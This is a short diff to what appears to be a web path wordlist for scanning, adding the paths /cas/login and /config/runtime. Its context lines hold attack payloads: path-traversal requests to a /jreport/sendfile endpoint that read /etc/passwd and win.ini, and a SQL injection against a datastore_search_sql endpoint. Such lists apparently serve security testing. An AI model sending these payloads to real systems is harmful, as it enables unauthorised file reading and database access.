@@ -343,3 +343,5 @@
 /jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd
 /jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
 /api/action/datastore_search_sql?sql=SELECT+ts_rewrite(%27a%27::tsquery,+%27SELECT+%27%27a%27%27::tsquery,+(SELECT+current_database())::tsquery%27)
+/cas/login
+/config/runtime
